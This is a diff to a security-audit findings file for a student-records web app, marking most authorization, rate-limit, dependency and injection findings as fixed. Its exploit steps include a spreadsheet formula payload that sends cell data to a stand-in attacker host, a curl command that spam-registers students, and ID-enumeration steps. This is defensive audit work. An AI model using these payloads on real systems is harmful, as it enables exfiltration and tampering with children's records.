@@ -6,11 +6,11 @@
     "category": "Authorization",
     "file": "backend/students/views.py:187, backend/students/views.py:232, backend/students/student_records_views_14day.py:18",
     "endpoint": "GET /api/students/<id>/xp/, GET /api/students/xp/leaderboard/, GET /api/students/<id>/14-day-history/",
-    "evidence": "audit/tests/api/test_authz_matrix.py::test_student_records_denied_to_volunteer and ::test_student_records_denied_to_admin1 returned HTTP 200 for a Class 1 volunteer and for Admin 1 reading a Class 4 student's XP, history and the full leaderboard (audit/static/api-tests-baseline.txt). Views use only IsAuthenticated.",
+    "evidence": "audit/tests/api/test_authz_matrix.py::test_student_records_denied_to_volunteer and ::test_student_records_denied_to_admin1 returned HTTP 200 for a Class 1 volunteer and for Admin 1 reading a Class 4 student's XP, history and the full leaderboard (audit/static/api-tests-baseline.txt). Views use only IsAuthenticated. FIX: commit fc981fa on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "1. Sign in as any volunteer (synthetic AUDA001, assigned Class 1). 2. GET /api/students/<id of a Class 4 student>/14-day-history/ with the Bearer token. 3. Response 200 with attendance, homework and XP history. 4. GET /api/students/xp/leaderboard/ returns every student's name, roll number, class and school.",
     "impact": "Any volunteer (self-registered publicly) or Admin 1 can read records of every child in the programme, beyond the volunteer-to-assigned-class rule.",
     "suggested_fix": "Allow Admin 2 (and superusers) for all three; allow a volunteer only for students in the group of the volunteer's assignment today; return 404 for unknown ids.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-002",
@@ -19,11 +19,11 @@
     "category": "Authorization",
     "file": "backend/students/views.py:29",
     "endpoint": "POST /api/students/register/",
-    "evidence": "test_authz_matrix.py::test_student_registration_requires_login: anonymous POST returned 201 Created. View declares permission_classes = [AllowAny].",
+    "evidence": "test_authz_matrix.py::test_student_registration_requires_login: anonymous POST returned 201 Created. View declares permission_classes = [AllowAny]. FIX: commit 4f3638f on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "curl -X POST http://127.0.0.1:8010/api/students/register/ -H 'Content-Type: application/json' -d '{\"name\":\"Spam\",\"student_class\":\"3\",\"school_name\":\"X\"}' -> 201 and a new roll number.",
     "impact": "Breaks the rule that only volunteers and admins register students; unlimited fake student rows pollute attendance, dashboards and the global roll-number sequence.",
     "suggested_fix": "Require an authenticated volunteer, Admin 1 or Admin 2 for student registration.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-003",
@@ -32,11 +32,11 @@
     "category": "Authentication",
     "file": "backend/config/settings.py (REST_FRAMEWORK has no throttle classes)",
     "endpoint": "POST /api/auth/login/, POST /api/teachers/login/, POST /api/auth/forgot-password/, POST /api/auth/reset-password/<uid>/<token>/, POST /api/teachers/register/, POST /api/admin2/volunteer/request-access/, POST /api/auth/demo-login/",
-    "evidence": "test_http_config.py::RateLimitTests: 12 consecutive wrong-password attempts against synthetic t_admin2 and AUDA001 returned [401 x12]; 12 reset requests returned [200 x12]. No 429 at any point.",
+    "evidence": "test_http_config.py::RateLimitTests: 12 consecutive wrong-password attempts against synthetic t_admin2 and AUDA001 returned [401 x12]; 12 reset requests returned [200 x12]. No 429 at any point. FIX: commit b5f9169 on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "Send repeated POST /api/auth/login/ with wrong passwords for a known admin username; every attempt is evaluated with no delay or lockout.",
     "impact": "Unlimited online password guessing against admin and volunteer accounts; reset-email flooding.",
     "suggested_fix": "Add DRF ScopedRateThrottle with per-IP limits on the public authentication endpoints.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-004",
@@ -45,11 +45,11 @@
     "category": "Frontend",
     "file": "frontend/package.json (@tanstack/react-start 1.168.32 -> @tanstack/start-server-core 1.169.17)",
     "endpoint": "All server-rendered frontend routes",
-    "evidence": "npm audit (audit/static/npm-audit.json): 'TanStack Router: Unauthenticated reflected XSS in TanStack Start server' affects start-server-core >=1.143.12 <1.169.39; installed 1.169.17 (npm ls). The app is built for SSR (Nitro/Cloudflare, frontend/.output/server).",
+    "evidence": "npm audit (audit/static/npm-audit.json): 'TanStack Router: Unauthenticated reflected XSS in TanStack Start server' affects start-server-core >=1.143.12 <1.169.39; installed 1.169.17 (npm ls). The app is built for SSR (Nitro/Cloudflare, frontend/.output/server). FIX: commit 9ac0707 on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt). After: npm ls shows @tanstack/start-server-core 1.169.45 and seroval 1.8.4; npm audit no longer lists any @tanstack package; tsc and vite build pass.",
     "exploit_steps": "Not exploited in this audit (no public exploit details used). Reachability: the vulnerable server package renders every route of the deployed app.",
     "impact": "Script execution in a visitor's browser; tokens are kept in localStorage, so a signed-in admin's JWT could be stolen.",
     "suggested_fix": "Upgrade @tanstack/react-start to a fixed release (>=1.170.0) and rebuild; verify the build and pages.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-005",
@@ -58,11 +58,11 @@
     "category": "Infrastructure",
     "file": "backend/requirements.txt:4",
     "endpoint": "Every DRF endpoint, including public ones",
-    "evidence": "pip-audit (audit/static/pip-audit.json): CVE-2026-114138 (quadratic Accept-header parsing), CVE-2026-114136 (charset codec memory amplification, unauthenticated), CVE-2026-114137 (TokenProxy delete; not used here). Fixed in 3.18.2.",
+    "evidence": "pip-audit (audit/static/pip-audit.json): CVE-2026-114138 (quadratic Accept-header parsing), CVE-2026-114136 (charset codec memory amplification, unauthenticated), CVE-2026-114137 (TokenProxy delete; not used here). Fixed in 3.18.2. FIX: commit b2db029 on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt). After: pip-audit no longer reports djangorestframework (audit/static/pip-audit-after.json).",
     "exploit_steps": "Not executed (would be a DoS test). Reachability: content negotiation and request parsing run on every DRF view, including AllowAny login.",
     "impact": "A single small request can tie up a worker or allocate large memory, taking the API down.",
     "suggested_fix": "Pin djangorestframework==3.18.2 (patch release) and re-run the test suite.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-006",
@@ -74,8 +74,8 @@
     "evidence": "Masked history scan (Stage 1, audit/00-recon.md section 9): fallback Admin 1/Admin 2 usernames/passwords CHA****/cha****, MIS****/mis****; SECRET_KEY djan**** (django-insecure). The current local SECRET_KEY is different (67 chars, not django-insecure).",
     "exploit_steps": "git log -p --all on the public repository shows the old values.",
     "impact": "If those admin passwords are still in use anywhere, anyone with repository access can sign in as Admin 1/Admin 2.",
-    "suggested_fix": "MUST ROTATE: change both admin passwords and any SECRET_KEY ever deployed with the old value. History rewrite is not done automatically.",
-    "status": "Confirmed"
+    "suggested_fix": "MUST ROTATE: change both admin passwords and any SECRET_KEY ever deployed with the old value. History rewrite is not done automatically. Owner action required (MUST ROTATE). Also: the local, git-ignored backend/.env.example contains the same SECRET_KEY and admin passwords as backend/.env; keep it ignored and replace its values with placeholders (backend/example.env added).",
+    "status": "Pending"
   },
   {
     "id": "JAAGO-007",
@@ -97,11 +97,11 @@
     "category": "Data",
     "file": "backend/admin2/volunteer_access_views.py:15",
     "endpoint": "POST /api/admin2/volunteer/request-access/",
-    "evidence": "test_idor_and_public.py: unknown ID -> 404, active ID -> 400 (different codes). With a pending request, the anonymous response contained volunteer_name, volunteer_user_id, volunteer_subject and volunteer_email (masked example: audc****@example.test). Volunteer IDs follow a guessable pattern (surname letters + subject letter + 3 digits).",
+    "evidence": "test_idor_and_public.py: unknown ID -> 404, active ID -> 400 (different codes). With a pending request, the anonymous response contained volunteer_name, volunteer_user_id, volunteer_subject and volunteer_email (masked example: audc****@example.test). Volunteer IDs follow a guessable pattern (surname letters + subject letter + 3 digits). FIX: commit 3490c79 on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt). Scope of fix: the anonymous response no longer contains name, ID, subject or email. Status-code enumeration remains and is tracked as JAAGO-023.",
     "exploit_steps": "POST {\"user_id\":\"<guess>\"} repeatedly; 404 vs 400 shows which IDs exist; a second POST for a removed volunteer returns their email.",
     "impact": "Unauthenticated enumeration of volunteer IDs and disclosure of removed volunteers' names and emails.",
     "suggested_fix": "Return only a message (no serialized request) to anonymous callers; consider one uniform response for unknown/active IDs; throttle the endpoint.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-009",
@@ -110,11 +110,11 @@
     "category": "Injection",
     "file": "backend/admin2/views.py:1135",
     "endpoint": "GET /api/admin2/assignments/export-excel/",
-    "evidence": "test_validation_injection.py::test_user_text_is_not_exported_as_formula: a volunteer name beginning with '=HYPERLINK(' was exported as formula cell C6 (openpyxl data_type 'f'). Volunteer names come from public self-registration.",
+    "evidence": "test_validation_injection.py::test_user_text_is_not_exported_as_formula: a volunteer name beginning with '=HYPERLINK(' was exported as formula cell C6 (openpyxl data_type 'f'). Volunteer names come from public self-registration. FIX: commit edb29a6 on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "Register a volunteer named '=HYPERLINK(\"http://attacker.invalid/?x=\"&B1,\"Click\")'; Admin 2 assigns them and opens the exported workbook; the cell is a live formula.",
     "impact": "Spreadsheet formulas run in Admin 2's Excel (links that exfiltrate cell contents, DDE prompts).",
     "suggested_fix": "Prefix text starting with =, +, -, @, tab or CR with an apostrophe / store as plain string.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-010",
@@ -123,11 +123,11 @@
     "category": "Authentication",
     "file": "backend/accounts/views.py:116-146",
     "endpoint": "POST /api/auth/forgot-password/",
-    "evidence": "test_http_config.py::test_smtp_failure_does_not_reveal_account: with send_mail mocked to raise, a known email returned 500 while an unknown email returned 200. ::test_reset_link_uses_configured_frontend: settings.JAAGO_FRONTEND_RESET_URL was ignored; the email link used the hardcoded fallback http://localhost:5173/reset-password.",
+    "evidence": "test_http_config.py::test_smtp_failure_does_not_reveal_account: with send_mail mocked to raise, a known email returned 500 while an unknown email returned 200. ::test_reset_link_uses_configured_frontend: settings.JAAGO_FRONTEND_RESET_URL was ignored; the email link used the hardcoded fallback http://localhost:5173/reset-password. FIX: commit 87929ca on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "When mail delivery fails, POST known vs unknown emails and compare status codes.",
     "impact": "Account-existence oracle during mail outages; reset emails point to a wrong host when only the Django setting is configured.",
     "suggested_fix": "Catch and log mail errors and return the same response; build the link from settings.JAAGO_FRONTEND_RESET_URL.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-011",
@@ -136,11 +136,11 @@
     "category": "Configuration",
     "file": "backend/accounts/management/commands/seed_demo_data.py:28-34",
     "endpoint": "manage.py seed_demo_data",
-    "evidence": "Code review: ADMIN1_PASSWORD / ADMIN2_PASSWORD fall back to a short default (adm****) when unset; the same default is printed in README.md and ARCHITECTURE.md.",
+    "evidence": "Code review: ADMIN1_PASSWORD / ADMIN2_PASSWORD fall back to a short default (adm****) when unset; the same default is printed in README.md and ARCHITECTURE.md. FIX: commit 5cea08a on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "If the seed command is run on a deployed server without the env vars, admin1/admin2 get the documented default password.",
     "impact": "Known default credentials for both admin roles.",
     "suggested_fix": "Keep the fallback only for local DEBUG runs; require the env vars otherwise.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-012",
@@ -188,11 +188,11 @@
     "category": "Reliability",
     "file": "backend/students/views.py:199",
     "endpoint": "GET /api/students/<id>/xp/",
-    "evidence": "test_validation_injection.py::test_unknown_student_xp_returns_404 received 500 (Student.DoesNotExist unhandled).",
+    "evidence": "test_validation_injection.py::test_unknown_student_xp_returns_404 received 500 (Student.DoesNotExist unhandled). FIX: commit fc981fa on security-audit-fixes; the related audit tests now pass (audit/static/api-tests-after.txt).",
     "exploit_steps": "GET /api/students/999999/xp/ with any token.",
     "impact": "Unhandled exception and error noise.",
     "suggested_fix": "Use get_object_or_404.",
-    "status": "Confirmed"
+    "status": "Fixed"
   },
   {
     "id": "JAAGO-016",
@@ -240,7 +240,7 @@
     "category": "Infrastructure",
     "file": "frontend/package.json, backend/requirements.txt",
     "endpoint": "n/a",
-    "evidence": "npm audit: xlsx (high, no fix) is a declared but never imported dependency; vite/launch-editor, cross-spawn, shell-quote, ws, source-map-js, minimatch, typescript-eslint are dev/build tools; follow-redirects (axios) is Node-only and the API calls run in the browser; seroval is fixed together with JAAGO-004; zod advisory concerns oversized collections in client-side form validation. pip-audit: PyJWT 2.14.0 advisories affect PyJWKClient and OKP keys (not used; HS256); Pillow 12.3.0 advisories affect image decoders/PDF/EPS (the app only draws text on a new image).",
+    "evidence": "npm audit: xlsx (high, no fix) is a declared but never imported dependency; vite/launch-editor, cross-spawn, shell-quote, ws, source-map-js, minimatch, typescript-eslint are dev/build tools; follow-redirects (axios) is Node-only and the API calls run in the browser; seroval is fixed together with JAAGO-004; zod advisory concerns oversized collections in client-side form validation. pip-audit: PyJWT 2.14.0 advisories affect PyJWKClient and OKP keys (not used; HS256); Pillow 12.3.0 advisories affect image decoders/PDF/EPS (the app only draws text on a new image). Update: seroval was refreshed to 1.8.4 with JAAGO-004. Remaining npm audit after fixes: 2 critical (cross-spawn, shell-quote), 7 high, 7 moderate, all in dev/build tooling or the unused xlsx package; pip-audit still lists Pillow (42) and PyJWT (2).",
     "exploit_steps": "n/a",
     "impact": "Low in current usage.",
     "suggested_fix": "Remove xlsx; upgrade dev tools and PyJWT in routine maintenance; plan Pillow 13 upgrade with testing.",
@@ -270,6 +270,32 @@
     "exploit_steps": "n/a",
     "impact": "Confusing extra public surface; no direct exploit found.",
     "suggested_fix": "Remove or clearly retire the legacy pages.",
+    "status": "Confirmed"
+  },
+  {
+    "id": "JAAGO-022",
+    "title": "Volunteer dashboard crashes during server rendering (localStorage on the server)",
+    "severity": "Low",
+    "category": "Frontend",
+    "file": "frontend/src/routes/volunteer.dashboard.jsx:24 (getCurrentUser -> frontend/src/services/api.js:39)",
+    "endpoint": "GET /volunteer/dashboard (SSR)",
+    "evidence": "Local crawl console: 'Switched to client rendering because the server rendering errored: localStorage is not defined' at VolunteerDashboard -> getCurrentUser -> tokenStorage.getUser.",
+    "exploit_steps": "Open /volunteer/dashboard directly; the server render throws and React falls back to client rendering.",
+    "impact": "Error noise and a slower first paint; no security impact found.",
+    "suggested_fix": "Read localStorage only in effects or guard with typeof window !== 'undefined'.",
+    "status": "Confirmed"
+  },
+  {
+    "id": "JAAGO-023",
+    "title": "Request-access status codes still reveal whether a volunteer ID exists",
+    "severity": "Low",
+    "category": "Data",
+    "file": "backend/admin2/volunteer_access_views.py",
+    "endpoint": "POST /api/admin2/volunteer/request-access/",
+    "evidence": "test_idor_and_public.py::test_responses_do_not_reveal_whether_volunteer_exists still fails after JAAGO-008: unknown ID -> 404, active ID -> 400. The endpoint is now limited to 5 requests/minute per IP (JAAGO-003).",
+    "exploit_steps": "POST guessed IDs (slowly) and compare 404 vs 400.",
+    "impact": "Slow enumeration of volunteer IDs; no personal data returned.",
+    "suggested_fix": "Return one generic response for unknown and non-removed IDs; this changes the request-access page wording, so it needs an owner decision.",
     "status": "Confirmed"
   }
 ]
